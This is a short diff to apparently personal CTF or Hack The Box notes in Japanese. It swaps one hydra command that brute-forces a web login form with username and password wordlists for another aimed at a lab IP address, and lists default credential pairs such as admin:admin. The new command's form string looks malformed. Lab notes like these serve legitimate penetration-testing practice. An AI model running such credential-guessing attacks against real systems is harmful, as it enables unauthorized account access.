@@ -68,7 +68,8 @@ password: tekitou
 
 ### ブラウザにログインして、それっぽいID/PWで試し見る
 
-hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordlists/password.lst domain.htb http-post-form "/path/index.php:name=^USER^&password=^PASS^&enter=Sign+in:Login name or password is incorrect" -V # Use https-post-form mode for httpS
+hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordlists/password.lst 10.129.95.225/ http-post-form "/:name=^USER^&password=^PASS:"
+
 ```text
 admin:admin
 guest:guest
